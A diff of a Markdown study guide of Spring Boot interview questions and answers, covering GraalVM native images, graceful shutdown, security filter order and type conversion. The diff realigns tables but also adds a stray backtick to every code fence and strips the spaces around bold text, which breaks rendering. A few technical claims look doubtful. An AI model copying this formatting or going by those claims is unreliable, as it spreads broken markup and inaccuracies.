+| **2. Reflection & Native Hint Generation**  | Spring AOT Reachability Engine                                  | • Emits `reflect-config.json` registering reachable classes/methods<br>• Emits `proxy-config.json` for JDK dynamic interfaces<br>• Bundles `resource-config.json` for embedded classpath resources<br>• Emits serialization and JNI bindings                     | Guarantees all dynamic reflection paths pass GraalVM's closed-world analysis without runtime failures. |
+| **3. Closed-World Static Analysis**         | GraalVM Substrate VM (`native-image`)                           | •**Closed-World Assumption**: Analyzes reachable call graphs from `main()`<br>•**Points-To Analysis**: Traces pointer flow and object allocations<br>•**Dead-Code Elimination**: Strips unreferenced classes, methods, and JARs                                  | Produces an ultra-lean binary containing only executed machine instructions.                           |
+| **4. Native Machine Code Compilation**      | Native Image LLVM / C++ Compiler Backend                        | • Compiles bytecode directly into architecture-specific machine code (ELF / Mach-O / PE)<br>• Embeds Substrate VM runtime (GC, thread scheduler, signal handlers)<br>• Writes single self-contained executable (~$50\text{MB} - 100\text{MB}$)                   | No external JVM required; runs as a bare-metal Linux/container process.                                |
+| **5. Production Runtime Execution**         | Substrate VM Runtime                                            | • Instant container cold-start ($50\text{ms} - 200\text{ms}$ vs $5\text{s} - 15\text{s}$ JVM)<br>• Tiny initial memory footprint ($50\text{MB} - 100\text{MB}$ RSS vs $300\text{MB} - 600\text{MB}$ JVM)<br>• Zero JIT warmup tiering or dynamic de-optimization | Ideal for Kubernetes scale-to-zero, serverless functions, and high-density microservice pods.          |
 
 
-```java
+```java`
 // ✅ Providing Native Hints for code that uses reflection
 @Configuration
 @ImportRuntimeHints(OrderServiceRuntimeHints.class)
@@ -3564,7 +3578,7 @@ Limitation 3: Build Time is 5-15 Minutes
   ✅ Workaround: Multi-stage Docker builds with GraalVM builder image
 ```
 
-```dockerfile
+```dockerfile`
 # Multi-stage native image build
 FROM ghcr.io/graalvm/native-image:21 AS builder
 WORKDIR /build
@@ -3580,19 +3594,19 @@ ENTRYPOINT ["./order-service"]
 # Final image: ~80MB, starts in 50ms, uses 80MB RAM
 ```
 
-| Metric | JVM (Spring Boot 3) | Native Image (GraalVM) |
-|---|---|---|
-| Startup time | 3-15 seconds | 50-200ms |
-| RSS memory | 300-600MB | 50-150MB |
-| Peak throughput | Higher (JIT optimized) | Slightly lower (no JIT) |
-| Build time | 30s | 8-15 minutes |
-| Docker image size | 300-700MB | 50-150MB |
-| Dynamic class loading | ✅ Yes | ❌ No |
-| JVM profiling (JFR) | ✅ Yes | ⚠️ Limited |
+| Metric                | JVM (Spring Boot 3)    | Native Image (GraalVM)  |
+| --------------------- | ---------------------- | ----------------------- |
+| Startup time          | 3-15 seconds           | 50-200ms                |
+| RSS memory            | 300-600MB              | 50-150MB                |
+| Peak throughput       | Higher (JIT optimized) | Slightly lower (no JIT) |
+| Build time            | 30s                    | 8-15 minutes            |
+| Docker image size     | 300-700MB              | 50-150MB                |
+| Dynamic class loading | ✅ Yes                  | ❌ No                    |
+| JVM profiling (JFR)   | ✅ Yes                  | ⚠️ Limited              |
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "You're using CGLIB for Spring AOP in your native image. Will it work?"
-- **Winning Answer**: "Not by default. CGLIB generates subclasses **at runtime** using bytecode manipulation — but native images use a closed-world model where no new classes can be generated at runtime. Spring Boot 3's AOT processing solves this by **generating the CGLIB proxy classes at build time**. The `spring-aot-maven-plugin` analyzes all `@Configuration` classes and pre-generates their CGLIB subclasses as plain `.class` files, which are compiled into the native binary. For application code, Spring handles this automatically. For third-party libraries that use CGLIB at runtime (outside Spring's purview), you need to add `@ReflectiveProxy` hints or switch to interface-based JDK dynamic proxies where possible."
+- **Winning Answer**: "Not by default. CGLIB generates subclasses **at runtime**using bytecode manipulation — but native images use a closed-world model where no new classes can be generated at runtime. Spring Boot 3's AOT processing solves this by**generating the CGLIB proxy classes at build time**. The `spring-aot-maven-plugin` analyzes all `@Configuration` classes and pre-generates their CGLIB subclasses as plain `.class` files, which are compiled into the native binary. For application code, Spring handles this automatically. For third-party libraries that use CGLIB at runtime (outside Spring's purview), you need to add `@ReflectiveProxy` hints or switch to interface-based JDK dynamic proxies where possible."
 
 ---
 
@@ -3603,7 +3617,7 @@ Your Kubernetes rolling update drops 50-100 requests every deployment because wh
 
 ##### 3. Standout Technical Answer
 
-```yaml
+```yaml`
 # application.yml — Graceful shutdown configuration
 server:
   shutdown: graceful  # Spring Boot waits for in-flight requests to complete
@@ -3620,7 +3634,7 @@ spring:
 # 5. JVM exits with code 0
 ```
 
-```yaml
+```yaml`
 # kubernetes deployment.yaml — preStop hook for probe propagation delay
 spec:
   containers:
@@ -3639,7 +3653,7 @@ spec:
   terminationGracePeriodSeconds: 60  # 60s > 10 (preStop) + 30 (graceful)
 ```
 
-```java
+```java`
 // Stop @Scheduled jobs gracefully on SIGTERM
 @Configuration
 public class ScheduledJobGracefulShutdownConfig {
@@ -3742,7 +3756,7 @@ You need to implement: (1) request ID propagation (add a `X-Request-ID` header t
 
 ##### 3. Standout Technical Answer
 
-```java
+```java`
 // Request ID + MDC propagation filter
 @Component
 @Order(1)  // Must run FIRST — before any logging occurs
@@ -3860,16 +3874,16 @@ public class SecurityConfig {
 > **Spring Security Filter Chain Execution & Traversal Pipeline**:
 > `HTTP Request` ➔ `Filter 1: RequestIdFilter (Order=1)` ➔ `Filter 2: RateLimitingFilter (Order=2)` ➔ `Filter 3: CorsFilter (Order=3)` ➔ `Filter 4: SecurityContextPersistenceFilter (Order=4)` ➔ `Filter 5: UsernamePasswordAuthenticationFilter (Order=5)` ➔ `Filter 6: BearerTokenAuthenticationFilter (Order=6)` ➔ `Filter 7: AuthorizationFilter (Order=7)` ➔ `DispatcherServlet & @RestController` ➔ `Response Traverses Filters Upward (Reverse Order)` ➔ `HTTP Response to Client`
 
-| Filter Execution Order | Filter Component | Core Responsibility & Invariants | Thread & Context Management | Failure Action |
-| :--- | :--- | :--- | :--- | :--- |
-| **1. Order = 1** | `RequestIdFilter` | Ingests or generates unique `X-Request-ID`; injects into SLF4J MDC | `MDC.put("requestId", ...)` placed in try-finally | Always passes to next filter; `finally` cleans MDC. |
-| **2. Order = 2** | `RateLimitingFilter` | Enforces token-bucket rate limits per client IP / API token via Redis | Atomic Redis `INCR` / `EXPIRE` Lua script | Rejects with HTTP 429 Too Many Requests; halts chain. |
-| **3. Order = 3** | `CorsFilter` | Evaluates CORS preflight `OPTIONS` and standard origin headers | Sets response headers (`Access-Control-Allow-*`) | Rejects unauthorized origins with HTTP 403. |
-| **4. Order = 4** | `SecurityContextPersistenceFilter` | Restores or initializes `SecurityContext` in `SecurityContextHolder` | `SecurityContextRepository.loadDeferredContext()` | Sets anonymous security context if unauthenticated. |
-| **5. Order = 5** | `UsernamePasswordAuthFilter` | Extracts form credentials (`j_username`, `j_password`) if enabled | Dispatches to `AuthenticationManager` | Bypassed if stateless REST API using JWT. |
-| **6. Order = 6** | `BearerTokenAuthFilter` | Parses and validates `Authorization: Bearer <JWT>` header | Populates `JwtAuthenticationToken` into `SecurityContext` | Throws `AuthenticationException`; emits HTTP 401. |
-| **7. Order = 7** | `AuthorizationFilter` | Evaluates RBAC/ABAC authorization rules and authority attributes | Reads `SecurityContextHolder.getContext().getAuthentication()` | Emits HTTP 403 Forbidden via `AccessDeniedHandler`. |
-| **Terminal Target** | `@RestController` | Executes business domain logic and returns response entity | Thread yields execution back to filter unwinding | Standard HTTP response (200, 201, etc.). |
+| Filter Execution Order | Filter Component                   | Core Responsibility & Invariants                                      | Thread & Context Management                                    | Failure Action                                        |
+| :--------------------- | :--------------------------------- | :-------------------------------------------------------------------- | :------------------------------------------------------------- | :---------------------------------------------------- |
+| **1. Order = 1**       | `RequestIdFilter`                  | Ingests or generates unique `X-Request-ID`; injects into SLF4J MDC    | `MDC.put("requestId", ...)` placed in try-finally              | Always passes to next filter; `finally` cleans MDC.   |
+| **2. Order = 2**       | `RateLimitingFilter`               | Enforces token-bucket rate limits per client IP / API token via Redis | Atomic Redis `INCR` / `EXPIRE` Lua script                      | Rejects with HTTP 429 Too Many Requests; halts chain. |
+| **3. Order = 3**       | `CorsFilter`                       | Evaluates CORS preflight `OPTIONS` and standard origin headers        | Sets response headers (`Access-Control-Allow-*`)               | Rejects unauthorized origins with HTTP 403.           |
+| **4. Order = 4**       | `SecurityContextPersistenceFilter` | Restores or initializes `SecurityContext` in `SecurityContextHolder`  | `SecurityContextRepository.loadDeferredContext()`              | Sets anonymous security context if unauthenticated.   |
+| **5. Order = 5**       | `UsernamePasswordAuthFilter`       | Extracts form credentials (`j_username`, `j_password`) if enabled     | Dispatches to `AuthenticationManager`                          | Bypassed if stateless REST API using JWT.             |
+| **6. Order = 6**       | `BearerTokenAuthFilter`            | Parses and validates `Authorization: Bearer <JWT>` header             | Populates `JwtAuthenticationToken` into `SecurityContext`      | Throws `AuthenticationException`; emits HTTP 401.     |
+| **7. Order = 7**       | `AuthorizationFilter`              | Evaluates RBAC/ABAC authorization rules and authority attributes      | Reads `SecurityContextHolder.getContext().getAuthentication()` | Emits HTTP 403 Forbidden via `AccessDeniedHandler`.   |
+| **Terminal Target**    | `@RestController`                  | Executes business domain logic and returns response entity            | Thread yields execution back to filter unwinding               | Standard HTTP response (200, 201, etc.).              |
 
 
 ##### 4. Follow-Up Trap Question & Winning Answer
@@ -3896,12 +3910,12 @@ public class SecurityConfig {
 ##### 3. Standout Technical Answer
 Spring Framework 3+ replaced the legacy JavaBeans `PropertyEditor` mechanism with a modern, strongly-typed, and stateless conversion subsystem centered around **`ConversionService`**. The SPI provides 4 progressive abstraction tiers:
 
-| Tier Level | SPI Interface | Mapping Cardinality | Contextual Metadata Access | Thread Safety & Guarantees | Primary Production Use Cases |
-| :--- | :--- | :--- | :--- | :--- | :--- |
-| **Tier 1 (Base)** | `Converter<S, T>` | Simple 1-to-1 conversion | No (Operates strictly on source `S` value) | Must be thread-safe and stateless | String to Enum, String to ISO Country Code, String to UUID |
-| **Tier 2 (Hierarchy)** | `ConverterFactory<S, R>` | 1-to-Hierarchy conversion ($S \to R_i$) | No (Dynamically resolves target subtype $R_i \text{ extends } R$) | Thread-safe factory instance | String to general `Enum` hierarchy, String to Number hierarchy |
-| **Tier 3 (Generic)** | `GenericConverter` | Complex N-to-N conversion | **Yes** (Full `TypeDescriptor` access for annotations and generics) | Thread-safe complex converter | Custom formatted String to localized Currency, Array to Collection conversion |
-| **Tier 4 (Guarded)** | `ConditionalGenericConverter` | N-to-N + Conditional Predicate | **Yes** (Evaluates `matches(sourceType, targetType)`) | Thread-safe conditional converter | Applied only when specific field annotations (e.g. `@DateTimeFormat`) are present |
+| Tier Level             | SPI Interface                 | Mapping Cardinality                      | Contextual Metadata Access                                          | Thread Safety & Guarantees        | Primary Production Use Cases                                                      |
+| :--------------------- | :---------------------------- | :--------------------------------------- | :------------------------------------------------------------------ | :-------------------------------- | :-------------------------------------------------------------------------------- |
+| **Tier 1 (Base)**      | `Converter<S, T>`             | Simple 1-to-1 conversion                 | No (Operates strictly on source `S` value)                          | Must be thread-safe and stateless | String to Enum, String to ISO Country Code, String to UUID                        |
+| **Tier 2 (Hierarchy)** | `ConverterFactory<S, R>`      | 1-to-Hierarchy conversion ($S \to R\_i$) | No (Dynamically resolves target subtype $R\_i \text{ extends } R$)  | Thread-safe factory instance      | String to general `Enum` hierarchy, String to Number hierarchy                    |
+| **Tier 3 (Generic)**| `GenericConverter`            | Complex N-to-N conversion                |**Yes** (Full `TypeDescriptor` access for annotations and generics) | Thread-safe complex converter     | Custom formatted String to localized Currency, Array to Collection conversion     |
+| **Tier 4 (Guarded)**| `ConditionalGenericConverter` | N-to-N + Conditional Predicate           |**Yes** (Evaluates `matches(sourceType, targetType)`)               | Thread-safe conditional converter | Applied only when specific field annotations (e.g. `@DateTimeFormat`) are present |
 
 > [!NOTE]
 > **Conversion SPI Hierarchy:**
@@ -3909,7 +3923,7 @@ Spring Framework 3+ replaced the legacy JavaBeans `PropertyEditor` mechanism wit
 
 **1. `Converter<S, T>` (The Standard 1-to-1 Workhorse):**
 Converts a single source type `S` into target type `T`. Pure, simple, and stateless:
-```java
+```java`
 @Component
 public class StringToIsoCountryCodeConverter implements Converter<String, IsoCountryCode> {
     @Override
@@ -3922,7 +3936,7 @@ public class StringToIsoCountryCodeConverter implements Converter<String, IsoCou
 
 **2. `ConverterFactory<S, R>` (1-to-Hierarchy Polymorphic Converter):**
 When you need to convert a source type to an entire hierarchy of classes (such as converting `String` to *any* Java `Enum` in your application), implementing separate `Converter` classes for 50 enums causes severe code duplication. `ConverterFactory` dynamically returns a specialized converter:
-```java
+```java`
 public class StringToEnumConverterFactory implements ConverterFactory<String, Enum> {
     @Override
     public <T extends Enum> Converter<String, T> getConverter(Class<T> targetType) {
@@ -3944,7 +3958,7 @@ public class StringToEnumConverterFactory implements ConverterFactory<String, En
 
 **3. `GenericConverter` & `ConditionalGenericConverter` (Complex Context-Aware Conversion):**
 When conversion requires inspecting annotations on the target field or handling multiple collection types, `GenericConverter` provides rich `TypeDescriptor` metadata:
-```java
+```java`
 public class MaskedStringConverter implements ConditionalGenericConverter {
     @Override
     public boolean matches(TypeDescriptor sourceType, TypeDescriptor targetType) {
@@ -3968,7 +3982,7 @@ public class MaskedStringConverter implements ConditionalGenericConverter {
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "Is a Spring `Converter<S, T>` thread-safe, and what happens if you inject a prototype or request-scoped dependency inside it?"
-- **Winning Answer**: "All converters registered with Spring's `ConversionService` (e.g. `GenericConversionService`) are stored as **shared singletons** inside a concurrent hash map (`Map<ConvertiblePair, ConvertersForPair>`). A single converter instance is invoked concurrently across all Tomcat worker threads. Therefore, a converter **MUST be strictly stateless and thread-safe**. If you inject mutable state into an instance field of a Converter, concurrent web requests will suffer non-deterministic data races. If you need request context (such as tenant ID or client Locale), access it dynamically through `RequestContextHolder.getRequestAttributes()` or `LocaleContextHolder.getLocale()`, never through mutable instance fields!"
+- **Winning Answer**: "All converters registered with Spring's `ConversionService` (e.g. `GenericConversionService`) are stored as **shared singletons**inside a concurrent hash map (`Map<ConvertiblePair, ConvertersForPair>`). A single converter instance is invoked concurrently across all Tomcat worker threads. Therefore, a converter**MUST be strictly stateless and thread-safe**. If you inject mutable state into an instance field of a Converter, concurrent web requests will suffer non-deterministic data races. If you need request context (such as tenant ID or client Locale), access it dynamically through `RequestContextHolder.getRequestAttributes()` or `LocaleContextHolder.getLocale()`, never through mutable instance fields!"
 
 ---
 
@@ -3985,18 +3999,18 @@ public class MaskedStringConverter implements ConditionalGenericConverter {
 
 ##### 3. Standout Technical Answer
 
-| Architectural Aspect | Legacy `PropertyEditor` (JavaBeans Standard) | Modern Spring `ConversionService` (Spring 3+) |
-| :--- | :--- | :--- |
-| **Package** | `java.beans.PropertyEditorSupport` (JDK standard) | `org.springframework.core.convert.ConversionService` |
-| **Statefulness** | **Stateful**: Stores converted value in internal field `private Object value` | **Stateless**: Pure input $\to$ output transformation method `T convert(S)` |
-| **Thread Safety** | **Fundamentally Thread-Unsafe**: Cannot be shared across threads | **100% Thread-Safe**: Singleton shared across all worker threads |
-| **Instantiation Lifecycle**| Instantiated **per HTTP request** inside controller `@InitBinder` | Instantiated **once** at application startup as singleton Spring bean |
-| **JVM Memory / GC Pressure**| Extreme Young Generation churn ($100\text{k requests} \Rightarrow 100\text{k editor objects}$) | **Zero per-request allocation**: Singleton reused perpetually |
-| **Supported Types** | String $\leftrightarrow$ Object only (`getAsText()` / `setAsText()`) | Any Type $\leftrightarrow$ Any Type ($S \leftrightarrow T$, including collections) |
+| Architectural Aspect         | Legacy `PropertyEditor` (JavaBeans Standard)                                                   | Modern Spring `ConversionService` (Spring 3+)                                      |
+| :--------------------------- | :--------------------------------------------------------------------------------------------- | :--------------------------------------------------------------------------------- |
+| **Package**                  | `java.beans.PropertyEditorSupport` (JDK standard)                                              | `org.springframework.core.convert.ConversionService`                               |
+| **Statefulness**|**Stateful**: Stores converted value in internal field `private Object value`                  | **Stateless**: Pure input $\to$ output transformation method `T convert(S)`        |
+| **Thread Safety**|**Fundamentally Thread-Unsafe**: Cannot be shared across threads                               | **100% Thread-Safe**: Singleton shared across all worker threads                   |
+| **Instantiation Lifecycle**  | Instantiated**per HTTP request**inside controller `@InitBinder`                                | Instantiated**once** at application startup as singleton Spring bean               |
+| **JVM Memory / GC Pressure**| Extreme Young Generation churn ($100\text{k requests} \Rightarrow 100\text{k editor objects}$) |**Zero per-request allocation**: Singleton reused perpetually                      |
+| **Supported Types**          | String $\leftrightarrow$ Object only (`getAsText()` / `setAsText()`)                           | Any Type $\leftrightarrow$ Any Type ($S \leftrightarrow T$, including collections) |
 
 **The Concurrency Disaster with `PropertyEditor`:**
 Because `PropertyEditorSupport` has internal mutable fields:
-```java
+```java`
 public class PropertyEditorSupport implements PropertyEditor {
     private Object value; // ❌ MUTABLE INSTANCE STATE!
 
@@ -4009,7 +4023,7 @@ If a developer registered a `PropertyEditor` as a singleton Spring bean, Thread 
 
 **The Modern `ConversionService` Solution:**
 Spring's `ConversionService` enforces functional purity:
-```java
+```java`
 public interface Converter<S, T> {
     T convert(S source); // Pure function: No mutable instance state!
 }
@@ -4041,10 +4055,10 @@ A single `DefaultConversionService` or `ApplicationConversionService` instance i
 
 Spring MVC uses two fundamentally separate, decoupled processing pipelines depending on the transport mechanism of the incoming data:
 
-| Pipeline | Ingress Data Sources | Dispatcher Method Argument Resolver | Data Binding / Serialization Subsystem | Conversion Mechanism & Customization Point | Exception & HTTP Error Response |
-| :--- | :--- | :--- | :--- | :--- | :--- |
-| **Pipeline A: URI & Form Data** | Query params (`@RequestParam`), Path variables (`@PathVariable`), Headers (`@RequestHeader`), Form fields | `RequestParamMethodArgumentResolver`, `PathVariableMethodArgumentResolver` | Spring `WebDataBinder` | Spring **`ConversionService`** (`Converter<S, T>`, `Formatter<T>`) | Throws `MethodArgumentTypeMismatchException` ──► HTTP 400 Bad Request |
-| **Pipeline B: HTTP Request Body** | Raw HTTP Request Body (`@RequestBody`), JSON, XML, Protocol Buffers | `RequestResponseBodyMethodProcessor` | Spring `HttpMessageConverter` infrastructure | **Jackson `ObjectMapper`** (`StdConverter<IN, OUT>`, custom deserializers) | Throws `HttpMessageNotReadableException` ──► HTTP 400 Bad Request |
+| Pipeline                          | Ingress Data Sources                                                                                      | Dispatcher Method Argument Resolver                                        | Data Binding / Serialization Subsystem       | Conversion Mechanism & Customization Point                                 | Exception & HTTP Error Response                                       |
+| :-------------------------------- | :-------------------------------------------------------------------------------------------------------- | :------------------------------------------------------------------------- | :------------------------------------------- | :------------------------------------------------------------------------- | :-------------------------------------------------------------------- |
+| **Pipeline A: URI & Form Data**   | Query params (`@RequestParam`), Path variables (`@PathVariable`), Headers (`@RequestHeader`), Form fields | `RequestParamMethodArgumentResolver`, `PathVariableMethodArgumentResolver` | Spring `WebDataBinder`                       | Spring**`ConversionService`** (`Converter<S, T>`, `Formatter<T>`)          | Throws `MethodArgumentTypeMismatchException` ──► HTTP 400 Bad Request |
+| **Pipeline B: HTTP Request Body**| Raw HTTP Request Body (`@RequestBody`), JSON, XML, Protocol Buffers                                       | `RequestResponseBodyMethodProcessor`                                       | Spring `HttpMessageConverter` infrastructure |**Jackson `ObjectMapper`** (`StdConverter<IN, OUT>`, custom deserializers) | Throws `HttpMessageNotReadableException` ──► HTTP 400 Bad Request     |
 
 > [!NOTE]
 > **Dual Transport Pipelines:**
@@ -4065,7 +4079,7 @@ Spring MVC uses two fundamentally separate, decoupled processing pipelines depen
 To support `Money` across both query parameters and JSON request bodies:
 1. Keep the Spring `Converter<String, Money>` for `@RequestParam` and `@PathVariable`.
 2. Add Jackson paired converters or deserializers for `@RequestBody`:
-```java
+```java`
 // 1. Spring Converter for @RequestParam / @PathVariable:
 @Component
 public class StringToMoneyConverter implements Converter<String, Money> {
@@ -4111,7 +4125,7 @@ public record ItemDto(
 
 While `Converter<S, T>` is agnostic to language, region, or display format, **`Formatter<T>`** is specifically designed for client-facing String-to-Object translations that vary by `Locale`:
 
-```java
+```java`
 public interface Formatter<T> extends Printer<T>, Parser<T> {
     String print(T object, Locale locale);
     T parse(String text, Locale locale) throws ParseException;
@@ -4121,7 +4135,7 @@ public interface Formatter<T> extends Printer<T>, Parser<T> {
 **Implementing a Declarative Annotation Formatter Factory:**
 To format a domain `MonetaryAmount` using a custom `@CurrencyFormat` annotation:
 
-```java
+```java`
 // 1. Declare Custom Annotation
 @Target({ElementType.FIELD, ElementType.PARAMETER})
 @Retention(RetentionPolicy.RUNTIME)
@@ -4159,7 +4173,7 @@ public class CurrencyFormatAnnotationFormatterFactory
 ```
 
 **Usage in Controller:**
-```java
+```java`
 @RestController
 @RequestMapping("/api/v1/billing")
 public class BillingController {
@@ -4177,7 +4191,7 @@ public class BillingController {
 
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "How does Spring know which `Locale` to pass to `Formatter.parse(text, locale)`, and what happens under high load if threads are reused?"
-- **Winning Answer**: "Spring MVC resolves the `Locale` at the beginning of each HTTP request via the configured **`LocaleResolver`** (such as `AcceptHeaderLocaleResolver` which reads the HTTP `Accept-Language` header, or `CookieLocaleResolver`). The resolved `Locale` is bound to the current thread via **`LocaleContextHolder`** (backed by a `ThreadLocal` or `NamedInheritableThreadLocal`). When `Formatter.parse()` executes, Spring retrieves the active locale from `LocaleContextHolder.getLocale()`. Crucially, when the request completes, `FrameworkServlet` executes a `finally` block calling `LocaleContextHolder.resetLocaleContext()`. This cleans up the thread state, ensuring that when the thread is returned to Tomcat's worker pool, subsequent requests on that thread do not accidentally inherit a stale client locale."
+- **Winning Answer**: "Spring MVC resolves the `Locale` at the beginning of each HTTP request via the configured **`LocaleResolver`**(such as `AcceptHeaderLocaleResolver` which reads the HTTP `Accept-Language` header, or `CookieLocaleResolver`). The resolved `Locale` is bound to the current thread via**`LocaleContextHolder`** (backed by a `ThreadLocal` or `NamedInheritableThreadLocal`). When `Formatter.parse()` executes, Spring retrieves the active locale from `LocaleContextHolder.getLocale()`. Crucially, when the request completes, `FrameworkServlet` executes a `finally` block calling `LocaleContextHolder.resetLocaleContext()`. This cleans up the thread state, ensuring that when the thread is returned to Tomcat's worker pool, subsequent requests on that thread do not accidentally inherit a stale client locale."
 
 ---
 
@@ -4198,7 +4212,7 @@ public class BillingController {
 Spring Boot provides two primary registration mechanisms:
 1. **Implicit Component Scanning**: Annotate your converter with `@Component`. Spring Boot's `WebMvcAutoConfiguration` and `FormattingConversionService` automatically collect all `Converter`, `GenericConverter`, and `Formatter` beans from the `ApplicationContext` during startup.
 2. **Explicit WebMvcConfigurer Registration**: Preferred for deterministic ordering and decoupling converters from component scanning:
-```java
+```java`
 @Configuration(proxyBeanMethods = false)
 public class WebMvcConversionConfig implements WebMvcConfigurer {
     @Override
@@ -4216,7 +4230,7 @@ Under GraalVM Native Image compilation, Java code is analyzed ahead-of-time unde
 - **Symptom**: In JVM mode (`java -jar`), URL parameter binding works seamlessly. In GraalVM native binary mode, the exact same URL throws `NoSuchMethodException` or `IllegalArgumentException: No enum constant`.
 
 **The Permanent Native Fix: `RuntimeHintsRegistrar`:**
-```java
+```java`
 public class ConversionRuntimeHints implements RuntimeHintsRegistrar {
     @Override
     public void registerHints(RuntimeHints hints, ClassLoader classLoader) {
@@ -4257,12 +4271,12 @@ public class NativeWebConfig {}
 
 ##### 3. Standout Technical Answer
 
-| Architectural Tier | Execution Boundary & Component | Transformation Mechanism | Input & Output Data Types | Failure Mode & HTTP Status |
-| :--- | :--- | :--- | :--- | :--- |
-| **Tier 1: Web Routing Boundary** | Spring MVC `WebDataBinder` | Spring `Converter<String, LocalDate>` | Query String `"2026-09-11"` ──► `LocalDate(2026, 9, 11)` | `MethodArgumentTypeMismatchException` ──► HTTP 400 Bad Request |
-| **Tier 2: Transport Boundary** | Jackson `MappingJackson2HttpMessageConverter` | Jackson `StdConverter<Long, Money>` | JSON integer `19999` ──► `Money(BigDecimal.valueOf(199.99), USD)` | `HttpMessageNotReadableException` ──► HTTP 400 Bad Request |
-| **Domain Layer** | Service Transaction Boundary (`@Transactional`) | Domain Constructor / Factory | Validates business invariants; constructs `PaymentEntity` | `DomainValidationException` ──► HTTP 422 Unprocessable Entity |
-| **Tier 3: Persistence Boundary** | Hibernate ORM / Jakarta Persistence | JPA `AttributeConverter<Money, String>` | Domain `Money(199.99, USD)` ──► PostgreSQL VARCHAR `"199.99 USD"` | `PersistenceException` ──► Transaction Rollback ──► HTTP 500 Internal Error |
+| Architectural Tier               | Execution Boundary & Component                  | Transformation Mechanism                | Input & Output Data Types                                         | Failure Mode & HTTP Status                                                  |
+| :------------------------------- | :---------------------------------------------- | :-------------------------------------- | :---------------------------------------------------------------- | :-------------------------------------------------------------------------- |
+| **Tier 1: Web Routing Boundary** | Spring MVC `WebDataBinder`                      | Spring `Converter<String, LocalDate>`   | Query String `"2026-09-11"` ──► `LocalDate(2026, 9, 11)`          | `MethodArgumentTypeMismatchException` ──► HTTP 400 Bad Request              |
+| **Tier 2: Transport Boundary**   | Jackson `MappingJackson2HttpMessageConverter`   | Jackson `StdConverter<Long, Money>`     | JSON integer `19999` ──► `Money(BigDecimal.valueOf(199.99), USD)` | `HttpMessageNotReadableException` ──► HTTP 400 Bad Request                  |
+| **Domain Layer**                 | Service Transaction Boundary (`@Transactional`) | Domain Constructor / Factory            | Validates business invariants; constructs `PaymentEntity`         | `DomainValidationException` ──► HTTP 422 Unprocessable Entity               |
+| **Tier 3: Persistence Boundary** | Hibernate ORM / Jakarta Persistence             | JPA `AttributeConverter<Money, String>` | Domain `Money(199.99, USD)` ──► PostgreSQL VARCHAR `"199.99 USD"` | `PersistenceException` ──► Transaction Rollback ──► HTTP 500 Internal Error |
 
 > [!IMPORTANT]
 > **End-to-End 3-Tier Data Transformation Pipeline:**
@@ -4270,7 +4284,7 @@ public class NativeWebConfig {}
 
 **The Code Blueprint across All 3 Tiers:**
 
-```java
+```java`
 // =========================================================================
 // TIER 1: Spring Web Converter (Query Parameter)
 // =========================================================================
@@ -4322,8 +4336,8 @@ public class MoneyToVarcharAttributeConverter implements AttributeConverter<Mone
 ##### 4. Follow-Up Trap Question & Winning Answer
 - **Trap Question**: "What happens if the JPA `AttributeConverter` throws an exception during Hibernate dirty checking / flush vs if Jackson throws an exception during request deserialization?"
 - **Winning Answer**: "The failure blast radius and HTTP semantics are completely different:
-  1. **Jackson Deserialization Failure**: Occurs **before** the controller method or `@Transactional` service is invoked. No database connection is acquired, no transaction is started. Spring catches `HttpMessageNotReadableException` and returns a clean **HTTP 400 Bad Request** to the client.
-  2. **JPA `AttributeConverter` Failure**: Occurs **at the very end of the transaction** during Hibernate's dirty-checking `flush()` phase (typically when the `@Transactional` method returns and Spring commits). The database transaction is marked for rollback, connection pool resources must be released, and Spring catches `TransactionSystemException` / `RollbackException`. The client receives an **HTTP 500 Internal Server Error** because the business transaction suffered a persistence failure."
+  1. **Jackson Deserialization Failure**: Occurs **before**the controller method or `@Transactional` service is invoked. No database connection is acquired, no transaction is started. Spring catches `HttpMessageNotReadableException` and returns a clean**HTTP 400 Bad Request** to the client.
+  2. **JPA `AttributeConverter` Failure**: Occurs **at the very end of the transaction**during Hibernate's dirty-checking `flush()` phase (typically when the `@Transactional` method returns and Spring commits). The database transaction is marked for rollback, connection pool resources must be released, and Spring catches `TransactionSystemException` / `RollbackException`. The client receives an**HTTP 500 Internal Server Error** because the business transaction suffered a persistence failure."
 
 ---
 
